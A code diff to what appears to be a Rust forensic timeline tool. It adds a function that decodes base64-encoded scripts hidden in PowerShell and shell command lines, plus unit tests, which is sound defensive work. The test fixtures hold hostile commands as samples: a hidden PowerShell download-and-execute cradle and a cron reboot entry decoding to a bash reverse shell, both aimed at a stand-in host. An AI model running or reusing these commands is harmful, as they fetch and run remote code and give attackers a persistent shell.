@@ -190,6 +190,88 @@ impl Row {
     }
 }
 
+/// What a command that carries its script encoded runs, for whoever reads the
+/// row: the script of `powershell -EncodedCommand <base64>` (any short form
+/// PowerShell takes: `-e`, `-ec`, `-enc`…), the text handed to
+/// `FromBase64String('…')`, and the text a shell pipes into `base64 -d`. Only
+/// what decodes to text is given; several pieces are given one under the other.
+/// None when the command carries nothing encoded, or what it carries is not text.
+pub fn decoded(command: &str) -> Option<String> {
+    // (a command line is short; one that is not is no place to look for a script by hand)
+    if command.len() > 256 * 1024 {
+        return None;
+    }
+    let lower = command.to_ascii_lowercase();
+    let pipes_base64 = ["base64 -d", "base64 --decode", "base64 -di", "base64 -D", "openssl base64 -d", "openssl enc -d"].iter().any(|p| command.contains(p) || lower.contains(&p.to_ascii_lowercase()));
+    let from_base64 = lower.contains("frombase64string");
+    let tokens: Vec<&str> = command.split(|c: char| c.is_whitespace() || matches!(c, '"' | '\'' | '(' | ')' | '`' | ';' | '|' | '<' | '>' | '{' | '}' | ',')).filter(|t| !t.is_empty()).collect();
+    let mut out: Vec<String> = Vec::new();
+    for (i, token) in tokens.iter().enumerate() {
+        let after_switch = i > 0 && {
+            let before = tokens[i - 1];
+            let name = before.trim_start_matches(['-', '/', '\u{2013}', '\u{2014}']).to_ascii_lowercase();
+            // -e, -ec, -enc ... -encodedcommand: PowerShell takes any prefix (-ep and -ex are other switches)
+            name.len() < before.len() && !name.is_empty() && ("encodedcommand".starts_with(&name) || name == "ec")
+        };
+        if !(after_switch || pipes_base64 || from_base64) || token.len() < 16 {
+            continue;
+        }
+        let Some(bytes) = base64(token) else { continue };
+        if bytes.len() < 4 {
+            continue;
+        }
+        // PowerShell's is UTF-16: every other byte of plain text is zero
+        let text = if bytes.iter().skip(1).step_by(2).filter(|&&b| b == 0).count() * 2 >= bytes.len() / 2 {
+            String::from_utf16_lossy(&bytes.chunks_exact(2).map(|c| u16::from_le_bytes([c[0], c[1]])).collect::<Vec<u16>>())
+        } else {
+            match String::from_utf8(bytes) {
+                Ok(t) => t,
+                Err(_) => continue,
+            }
+        };
+        let text = text.trim_matches(|c: char| c.is_whitespace() || c == '\u{feff}').to_string();
+        let total = text.chars().count();
+        let plain = text.chars().filter(|c| c.is_ascii_graphic() || c.is_whitespace() || c.is_alphabetic()).count();
+        // (a path or a word of the command that happens to be base64 decodes to noise: left out)
+        if total < 3 || plain * 100 < total * 90 || text.chars().any(|c| c == '\u{fffd}') {
+            continue;
+        }
+        if !out.contains(&text) {
+            out.push(text);
+        }
+    }
+    (!out.is_empty()).then(|| out.join("\n"))
+}
+
+/// Standard Base64 (and the one of URLs), padding optional. None for a
+/// character outside the alphabet, or a length no encoder gives.
+fn base64(s: &str) -> Option<Vec<u8>> {
+    let body = s.trim_end_matches('=');
+    if body.len() % 4 == 1 || s.len() - body.len() > 2 {
+        return None;
+    }
+    let mut out = Vec::with_capacity(body.len() / 4 * 3 + 2);
+    let (mut acc, mut bits) = (0u32, 0u32);
+    for c in body.bytes() {
+        let v = match c {
+            b'A'..=b'Z' => c - b'A',
+            b'a'..=b'z' => c - b'a' + 26,
+            b'0'..=b'9' => c - b'0' + 52,
+            b'+' | b'-' => 62,
+            b'/' | b'_' => 63,
+            _ => return None,
+        };
+        acc = (acc << 6) | v as u32;
+        bits += 6;
+        if bits >= 8 {
+            bits -= 8;
+            out.push((acc >> bits) as u8);
+            acc &= (1 << bits) - 1;
+        }
+    }
+    Some(out)
+}
+
 /// What is said of a timeline some of whose lines did not have the 19 columns
 /// (`ERR_CASE_TIMELINE_ROWS`); nothing when every line had them.
 pub fn odd_rows_said(odd: usize) -> Option<String> {
@@ -1356,6 +1438,59 @@ mod tests {
         std::fs::write(&b, format!("{}\nshort,too\n", csv_out::HEADER)).unwrap();
         assert_eq!(Timeline::load_many(&[a, b]).unwrap().odd_rows, 2);
         let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    /// The script a command carries encoded is read out of it; what is not one is left alone.
+    #[test]
+    fn the_script_a_command_carries_encoded_is_read_out_of_it() {
+        let utf16 = |s: &str| s.encode_utf16().flat_map(|u| u.to_le_bytes()).collect::<Vec<u8>>();
+        let b64 = |bytes: &[u8]| {
+            const A: &[u8; 64] = b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/";
+            let mut out = String::new();
+            for chunk in bytes.chunks(3) {
+                let n = (chunk[0] as u32) << 16 | (*chunk.get(1).unwrap_or(&0) as u32) << 8 | *chunk.get(2).unwrap_or(&0) as u32;
+                for k in 0..4 {
+                    out.push(if k <= chunk.len() { A[(n >> (18 - 6 * k) & 63) as usize] as char } else { '=' });
+                }
+            }
+            out
+        };
+        let script = "IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.7/a.ps1')";
+        let enc = b64(&utf16(script));
+        // every form of the switch PowerShell takes, quoted or not, with or without its padding
+        for cmd in [
+            format!("powershell.exe -NoP -W Hidden -EncodedCommand {enc}"),
+            format!("powershell -enc {enc}"),
+            format!("cmd /c powershell -e \"{enc}\""),
+            format!("pwsh -ec {}", enc.trim_end_matches('=')),
+            format!("POWERSHELL /ENCODEDCOMMAND {enc} -NonInteractive"),
+        ] {
+            assert_eq!(decoded(&cmd).as_deref(), Some(script), "{cmd}");
+        }
+        // -ep and -ex are other switches; a file after -e that is not base64 text is not a script
+        assert_eq!(decoded(&format!("powershell -ep Bypass -File {enc}")), None);
+        assert_eq!(decoded(r"powershell -ex Bypass C:\Users\Public\updater_service_host.ps1"), None);
+        assert_eq!(decoded("powershell -e C:\\Tools\\run_the_inventory.ps1"), None);
+        // a shell that decodes what it is handed
+        assert_eq!(decoded("User Cron: @reboot echo YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTguNTEuMTAwLjcvNDQ0NCAwPiYx | base64 -d | bash").as_deref(), Some("bash -i >& /dev/tcp/198.51.100.7/4444 0>&1"));
+        assert_eq!(decoded("sh -c 'echo aGVsbG8gd29ybGQgYWdhaW4= |base64 --decode|sh'").as_deref(), Some("hello world again"));
+        // the text handed to FromBase64String, UTF-16 or not
+        let inner = b64(&utf16("Start-Process calc.exe"));
+        assert_eq!(decoded(&format!("powershell -c \"iex([Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('{inner}')))\"")).as_deref(), Some("Start-Process calc.exe"));
+        // two pieces, one under the other; the same piece twice is said once
+        let two = format!("echo {} | base64 -d; echo {} | base64 -d; echo {} | base64 -d", b64(b"first piece of it"), b64(b"second piece of it"), b64(b"first piece of it"));
+        assert_eq!(decoded(&two).as_deref(), Some("first piece of it\nsecond piece of it"));
+        // nothing encoded, noise, and what is not text
+        for cmd in ["", r"C:\Program Files\Common Files\svc.exe -k netsvcs", "/usr/sbin/cron -f", "base64 -d /etc/a_file_with_a_long_name_here", &format!("echo {} | base64 -d > /tmp/x", b64(&[0x7f, 0x45, 0x4c, 0x46, 2, 1, 1, 0, 0xff, 0xfe, 0x90, 0x80, 0x81, 0x82, 0x83, 0x84, 0x85]))] {
+            assert_eq!(decoded(cmd), None, "{cmd}");
+        }
+        // base64 itself: lengths no encoder gives, a character outside the alphabet
+        assert_eq!(base64("aGk="), Some(b"hi".to_vec()));
+        assert_eq!(base64("aGk"), Some(b"hi".to_vec()));
+        assert_eq!(base64("a"), None);
+        assert_eq!(base64("aGk==="), None);
+        assert_eq!(base64("aG k="), None);
+        assert_eq!(base64("_-8="), Some(vec![0xff, 0xef]));
     }
 
     #[test]
